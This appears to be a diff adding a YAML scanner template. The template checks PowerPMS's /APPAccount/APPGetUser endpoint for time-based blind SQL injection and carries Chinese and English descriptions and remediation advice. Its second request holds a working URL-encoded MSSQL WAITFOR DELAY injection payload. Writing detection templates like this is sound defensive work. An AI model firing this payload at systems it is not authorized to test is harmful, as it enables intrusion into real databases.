@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0532
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /APPAccount/APPGetUser?name=1)
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 基线步骤：参数提交正常值，测量响应耗时
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /APPAccount/APPGetUser?name=1%27%29%3BWAITFOR+DELAY+%270%3A0%3A5%27--
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 注入步骤：拼接延时载荷（仅延时探测，不取数）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: PowerPMS APPGetUser接口 SQL注入（时间盲注）
+    Description: |-
+      PowerPMS的 /APPAccount/APPGetUser 接口存在SQL注入漏洞。
+      基线时间盲注：第 1 步参数提交正常值；第 2 步注入 MSSQL WAITFOR 延时；注入趟耗时 ≥ 基线 + 4000ms 即判定。基线在同趟内实测，自动适应目标负载；只做延时探测，不取数。
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置（注入类轮换数据库凭据、文件读取类排查敏感文件是否泄露、命令执行类排查失陷迹象）。
+    AffectedProducts: PowerPMS
+  en:
+    Name: PowerPMS SQL Injection (Time-based Blind)
+    Description: |-
+      The /APPAccount/APPGetUser endpoint of PowerPMS is affected.
+      Baseline time-based blind: step 1 submits a benign value; step 2 injects MSSQL WAITFOR delay; an injected pass taking >= baseline + 4000 ms confirms it. The baseline is measured in the same pass; delay probing only, no data access.
+      Misses when the backend lacks the delay function or the endpoint requires authentication; verify after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation to the endpoint; remediate by vulnerability type after a hit.
+    AffectedProducts: PowerPMS
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
